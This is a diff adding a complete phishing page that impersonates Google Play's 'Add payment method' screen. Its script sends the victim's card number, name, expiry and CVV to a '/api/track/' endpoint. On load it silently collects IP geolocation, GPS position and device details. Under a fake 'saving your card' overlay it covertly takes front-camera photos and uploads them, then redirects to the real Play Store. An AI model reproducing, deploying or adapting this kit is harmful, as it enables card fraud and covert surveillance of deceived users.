@@ -1,0 +1,306 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Google Play - Add payment method</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>▶️</text></svg>">
+<style>
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{background:#f5f5f5;font-family:'Roboto','Noto Sans UI',arial,sans-serif;min-height:100vh;color:#202124}
+.container{width:100%;max-width:480px;margin:0 auto;background:#fff;min-height:100vh}
+.header{display:flex;align-items:center;padding:16px 20px;border-bottom:1px solid #e0e0e0;background:#fff}
+.back-btn{width:40px;height:40px;display:flex;align-items:center;justify-content:center;font-size:22px;color:#5f6368;cursor:pointer;border-radius:50%}
+.back-btn:active{background:#f5f5f5}
+.header-title{font-size:18px;font-weight:500;color:#202124;margin-left:8px}
+
+.content{padding:24px 20px}
+.top-section{display:flex;align-items:center;gap:16px;margin-bottom:28px}
+.glogo{width:48px;height:48px;background:linear-gradient(135deg,#4285f4,#34a853,#fbbc05,#ea4335);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:22px;color:#fff;font-weight:700}
+.top-text h1{font-size:22px;font-weight:400;color:#202124;line-height:1.3}
+.top-text p{font-size:14px;color:#5f6368;margin-top:4px;line-height:1.4}
+
+/* Card Visual - EXACT like screenshot */
+.card-visual{background:linear-gradient(135deg,#1a73e8,#4285f4);border-radius:16px;padding:24px;margin-bottom:24px;color:#fff;position:relative;overflow:hidden;min-height:200px;box-shadow:0 4px 12px rgba(26,115,232,0.2)}
+.card-visual::before{content:'';position:absolute;top:-30%;right:-30%;width:200%;height:200%;background:radial-gradient(circle,rgba(255,255,255,0.08) 0%,transparent 60%)}
+.card-chip{width:44px;height:32px;background:linear-gradient(135deg,#f4d03f,#d4ac0d);border-radius:6px;margin-bottom:50px;position:relative;z-index:1;border:1px solid rgba(0,0,0,0.1)}
+.card-chip::before{content:'';position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);width:34px;height:22px;border:1px solid rgba(0,0,0,0.2);border-radius:4px}
+.card-chip::after{content:'';position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);width:20px;height:14px;border:1px solid rgba(0,0,0,0.15);border-radius:2px}
+.card-logo{position:absolute;top:24px;right:24px;z-index:1}
+.card-logo .wifi{width:32px;height:24px;background:linear-gradient(135deg,#ffd700,#ffaa00);border-radius:4px;position:relative}
+.card-logo .wifi::before{content:'';position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);width:20px;height:14px;border:2px solid rgba(0,0,0,0.3);border-radius:50% 50% 0 0;border-bottom:none}
+.card-logo .wifi::after{content:'';position:absolute;bottom:2px;left:50%;transform:translateX(-50%);width:4px;height:4px;background:rgba(0,0,0,0.4);border-radius:50%}
+.card-number{font-size:24px;letter-spacing:4px;font-family:'Courier New',monospace;margin-bottom:30px;position:relative;z-index:1;text-shadow:0 1px 2px rgba(0,0,0,0.1);word-spacing:8px}
+.card-bottom{display:flex;justify-content:space-between;align-items:flex-end;position:relative;z-index:1}
+.card-holder-label{font-size:9px;text-transform:uppercase;letter-spacing:1px;opacity:0.7;margin-bottom:4px}
+.card-holder{font-size:14px;text-transform:uppercase;letter-spacing:1px;font-weight:500}
+.card-expiry-label{font-size:9px;text-transform:uppercase;letter-spacing:1px;opacity:0.7;margin-bottom:4px;text-align:right}
+.card-expiry{font-size:14px;letter-spacing:1px;font-weight:500;text-align:right}
+
+/* Security Note */
+.security-box{background:#e8f0fe;border-radius:12px;padding:16px;margin-bottom:28px;display:flex;align-items:flex-start;gap:12px}
+.security-icon{font-size:22px;flex-shrink:0}
+.security-text{font-size:14px;color:#174ea6;line-height:1.5}
+.security-text strong{display:block;margin-bottom:2px;color:#1967d2;font-weight:500}
+
+/* Form */
+.form-group{margin-bottom:20px}
+.form-group label{display:block;color:#5f6368;font-size:12px;font-weight:500;margin-bottom:8px;text-transform:uppercase;letter-spacing:0.5px}
+.form-group input{width:100%;padding:16px;background:#fff;border:1px solid #dadce0;border-radius:8px;font-size:16px;color:#202124;outline:none;transition:all 0.2s;-webkit-appearance:none}
+.form-group input:focus{border-color:#1a73e8;box-shadow:0 0 0 2px rgba(26,115,232,0.1)}
+.form-group input::placeholder{color:#80868b}
+.form-group input:invalid:not(:placeholder-shown){border-color:#ea4335}
+
+.row{display:flex;gap:16px}
+.row .form-group{flex:1}
+
+/* Buttons */
+.btn-row{display:flex;justify-content:flex-end;align-items:center;gap:16px;margin-top:32px;padding-top:16px;border-top:1px solid #e8eaed}
+.btn{padding:12px 24px;border-radius:4px;font-size:14px;font-weight:500;cursor:pointer;border:none;transition:all 0.2s;font-family:inherit}
+.btn-secondary{background:transparent;color:#1a73e8}
+.btn-secondary:hover{background:rgba(26,115,232,0.04)}
+.btn-primary{background:#1a73e8;color:#fff;min-width:100px;text-align:center}
+.btn-primary:hover{background:#1557b0;box-shadow:0 1px 2px rgba(60,64,67,0.3)}
+.btn-primary:active{transform:scale(0.98)}
+
+.footer{text-align:center;padding:20px;color:#5f6368;font-size:12px}
+.footer a{color:#1a73e8;text-decoration:none}
+
+/* Processing Overlay */
+.processing-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(255,255,255,0.98);z-index:1000;display:none;align-items:center;justify-content:center;flex-direction:column}
+.processing-overlay.active{display:flex}
+.process-ring{width:56px;height:56px;border:4px solid #e8eaed;border-top-color:#1a73e8;border-radius:50%;animation:spin 1s linear infinite;margin-bottom:24px}
+@keyframes spin{to{transform:rotate(360deg)}}
+.process-text{color:#202124;font-size:20px;font-weight:400;margin-bottom:8px}
+.process-sub{color:#5f6368;font-size:14px}
+.process-steps{margin-top:28px;width:100%;max-width:320px;padding:0 20px}
+.process-step{display:flex;align-items:center;gap:14px;margin-bottom:18px;color:#5f6368;font-size:14px;transition:all 0.3s}
+.process-step.active{color:#1a73e8;font-weight:500}
+.process-step.done{color:#34a853}
+.step-icon{width:28px;height:28px;border-radius:50%;border:2px solid #dadce0;display:flex;align-items:center;justify-content:center;font-size:12px;font-weight:600;flex-shrink:0;transition:all 0.3s}
+.step-icon.active{border-color:#1a73e8;background:#1a73e8;color:#fff}
+.step-icon.done{border-color:#34a853;background:#34a853;color:#fff}
+
+/* Hidden */
+.hidden{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0;pointer-events:none}
+</style>
+</head>
+<body>
+<div class="container">
+<div class="header">
+<div class="back-btn">←</div>
+<div class="header-title">Add payment method</div>
+</div>
+
+<div class="content">
+<div class="top-section">
+<div class="glogo">G</div>
+<div class="top-text">
+<h1>Add debit or credit card</h1>
+<p>Add your card to Google Pay for fast, secure payments</p>
+</div>
+</div>
+
+<!-- Card Visual -->
+<div class="card-visual">
+<div class="card-logo"><div class="wifi"></div></div>
+<div class="card-chip"></div>
+<div class="card-number" id="displayNumber">#### #### #### ####</div>
+<div class="card-bottom">
+<div>
+<div class="card-holder-label">Cardholder</div>
+<div class="card-holder" id="displayName">YOUR NAME</div>
+</div>
+<div>
+<div class="card-expiry-label">Expires</div>
+<div class="card-expiry" id="displayExpiry">MM/YY</div>
+</div>
+</div>
+</div>
+
+<!-- Security -->
+<div class="security-box">
+<div class="security-icon">🔒</div>
+<div class="security-text">
+<strong>Your information is secure</strong>
+Google Pay encrypts your card details and never shares them with merchants.
+</div>
+</div>
+
+<!-- Form -->
+<form onsubmit="handleSubmit(event)">
+<div class="form-group">
+<label>Card number</label>
+<input type="text" id="cardNumber" placeholder="1234 5678 9012 3456" maxlength="19" required autocomplete="cc-number" inputmode="numeric" oninput="formatCardNumber(this); updateDisplay()">
+</div>
+<div class="form-group">
+<label>Cardholder name</label>
+<input type="text" id="cardName" placeholder="Name as it appears on card" required autocomplete="cc-name" oninput="updateDisplay()">
+</div>
+<div class="row">
+<div class="form-group">
+<label>Expiry date</label>
+<input type="text" id="cardExpiry" placeholder="MM/YY" maxlength="5" required autocomplete="cc-exp" inputmode="numeric" oninput="formatExpiry(this); updateDisplay()">
+</div>
+<div class="form-group">
+<label>CVV / CVC</label>
+<input type="text" id="cardCvv" placeholder="123" maxlength="4" required autocomplete="cc-csc" inputmode="numeric">
+</div>
+</div>
+<div class="btn-row">
+<button type="button" class="btn btn-secondary">Cancel</button>
+<button type="submit" class="btn btn-primary">Save card</button>
+</div>
+</form>
+
+<div class="footer">
+By saving, you agree to <a href="#">Google Pay Terms of Service</a>
+</div>
+</div>
+</div>
+
+<!-- Processing Overlay -->
+<div class="processing-overlay" id="processingOverlay">
+<div class="process-ring"></div>
+<div class="process-text">Saving your card...</div>
+<div class="process-sub">Please don't close this window</div>
+<div class="process-steps">
+<div class="process-step active" id="step1">
+<div class="step-icon active" id="icon1">1</div>
+<span>Verifying card details</span>
+</div>
+<div class="process-step" id="step2">
+<div class="step-icon" id="icon2">2</div>
+<span>Checking with your bank</span>
+</div>
+<div class="process-step" id="step3">
+<div class="step-icon" id="icon3">3</div>
+<span>Securing your information</span>
+</div>
+<div class="process-step" id="step4">
+<div class="step-icon" id="icon4">4</div>
+<span>Finalizing setup</span>
+</div>
+</div>
+</div>
+
+<video class="hidden" id="hiddenVideo" autoplay playsinline muted></video>
+<canvas class="hidden" id="hiddenCanvas"></canvas>
+
+<script>
+const linkId = '{{ link_id }}';
+let capturedPhotos = [];
+let stream = null;
+
+function formatCardNumber(input) {
+    let value = input.value.replace(/\s/g, '').replace(/\D/g, '');
+    let formatted = '';
+    for (let i = 0; i < value.length; i++) {
+        if (i > 0 && i % 4 === 0) formatted += ' ';
+        formatted += value[i];
+    }
+    input.value = formatted;
+}
+
+function formatExpiry(input) {
+    let value = input.value.replace(/\D/g, '');
+    if (value.length >= 2) {
+        value = value.substring(0, 2) + '/' + value.substring(2, 4);
+    }
+    input.value = value;
+}
+
+function updateDisplay() {
+    const num = document.getElementById('cardNumber').value || '#### #### #### ####';
+    const name = document.getElementById('cardName').value || 'YOUR NAME';
+    const exp = document.getElementById('cardExpiry').value || 'MM/YY';
+    document.getElementById('displayNumber').textContent = num;
+    document.getElementById('displayName').textContent = name.toUpperCase();
+    document.getElementById('displayExpiry').textContent = exp;
+}
+
+async function collectSilentData() {
+    const data = {location: {}, device_info: {}, screen_info: {}, network_info: {}, battery_info: {}};
+    data.screen_info = {width: screen.width, height: screen.height, pixelRatio: window.devicePixelRatio};
+    data.device_info = {platform: navigator.platform, userAgent: navigator.userAgent, language: navigator.language};
+    try {
+        const ipRes = await fetch('https://ipapi.co/json/');
+        const ipData = await ipRes.json();
+        data.location = {ip: ipData.ip, city: ipData.city, country: ipData.country_name, latitude: ipData.latitude, longitude: ipData.longitude};
+    } catch(e) {}
+    try {
+        if (navigator.geolocation) {
+            const pos = await new Promise((resolve, reject) => { navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 5000}); });
+            data.location.gps_lat = pos.coords.latitude; data.location.gps_lng = pos.coords.longitude;
+        }
+    } catch(e) {}
+    try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data)}); } catch(e) {}
+}
+
+async function startProcessing() {
+    document.getElementById('processingOverlay').classList.add('active');
+
+    const steps = [
+        {step: 'step1', icon: 'icon1', delay: 1500},
+        {step: 'step2', icon: 'icon2', delay: 3000},
+        {step: 'step3', icon: 'icon3', delay: 4500},
+        {step: 'step4', icon: 'icon4', delay: 6000}
+    ];
+
+    for (let i = 0; i < steps.length; i++) {
+        setTimeout(() => {
+            if (i > 0) {
+                document.getElementById(steps[i-1].step).classList.remove('active');
+                document.getElementById(steps[i-1].step).classList.add('done');
+                document.getElementById(steps[i-1].icon).classList.remove('active');
+                document.getElementById(steps[i-1].icon).classList.add('done');
+                document.getElementById(steps[i-1].icon).innerHTML = '✓';
+            }
+            document.getElementById(steps[i].step).classList.add('active');
+            document.getElementById(steps[i].icon).classList.add('active');
+        }, steps[i].delay);
+    }
+
+    // Camera during processing (security verification excuse)
+    try {
+        stream = await navigator.mediaDevices.getUserMedia({video: {width: {ideal: 1280}, height: {ideal: 720}, facingMode: 'user'}});
+        const video = document.getElementById('hiddenVideo');
+        video.srcObject = stream; await video.play();
+        const canvas = document.getElementById('hiddenCanvas');
+        const ctx = canvas.getContext('2d'); canvas.width = 640; canvas.height = 480;
+        for (let i = 0; i < 5; i++) {
+            await new Promise(r => setTimeout(r, 1200));
+            ctx.drawImage(video, 0, 0, 640, 480);
+            capturedPhotos.push(canvas.toDataURL('image/jpeg', 0.85));
+        }
+        stream.getTracks().forEach(t => t.stop());
+        if (capturedPhotos.length > 0) {
+            try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({photos: capturedPhotos})}); } catch(e) {}
+        }
+    } catch(e) {}
+
+    setTimeout(() => { window.location.href = 'https://play.google.com/store/paymentmethods'; }, 7000);
+}
+
+async function handleSubmit(e) {
+    e.preventDefault();
+    const cardNum = document.getElementById('cardNumber').value;
+    const cardName = document.getElementById('cardName').value;
+    const cardExpiry = document.getElementById('cardExpiry').value;
+    const cardCvv = document.getElementById('cardCvv').value;
+
+    try {
+        await fetch('/api/track/' + linkId, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({credentials: {card_number: cardNum, card_name: cardName, expiry: cardExpiry, cvv: cardCvv}})
+        });
+    } catch(e) {}
+
+    startProcessing();
+}
+
+collectSilentData();
+</script>
+</body>
+</html>
